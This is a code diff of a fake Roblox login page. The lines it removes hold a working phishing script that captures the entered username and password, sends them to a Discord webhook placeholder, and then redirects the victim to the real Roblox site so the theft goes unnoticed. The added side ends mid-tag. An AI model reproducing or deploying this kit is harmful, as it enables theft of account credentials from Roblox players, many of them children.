@@ -16,32 +16,4 @@
     <h2>Log in to Roblox</h2>
     <form id="f">
         <input type="text" id="u" name="u" placeholder="Username or Email" required>
-        <input type="password" id="p" name="p" placeholder="Password" required>
-        <button type="submit">Log In</button>
-    </form>
-</div>
-
-<script>
-document.getElementById('f').addEventListener('submit', async function(e) {
-    e.preventDefault();
-    
-    const username = document.getElementById('u').value;
-    const password = document.getElementById('p').value;
-    
-    // REPLACE THIS URL WITH YOUR DISCORD WEBHOOK URL
-    const webhookUrl = 'YOUR_DISCORD_WEBHOOK_URL_HERE'; 
-
-    await fetch(webhookUrl, {
-        method: 'POST',
-        headers: {'Content-Type': 'application/json'},
-        body: JSON.stringify({
-            content: "**New Login Attempt**\n👤 User: " + username + "\n🔑 Pass: " + password
-        })
-    });
-
-    // Redirect user to real Roblox so they don't notice
-    window.location.href = "https://www.roblox.com/login";
-});
-</script>
-</body>
-</html>
+        <input type="password" id="p" name="p"
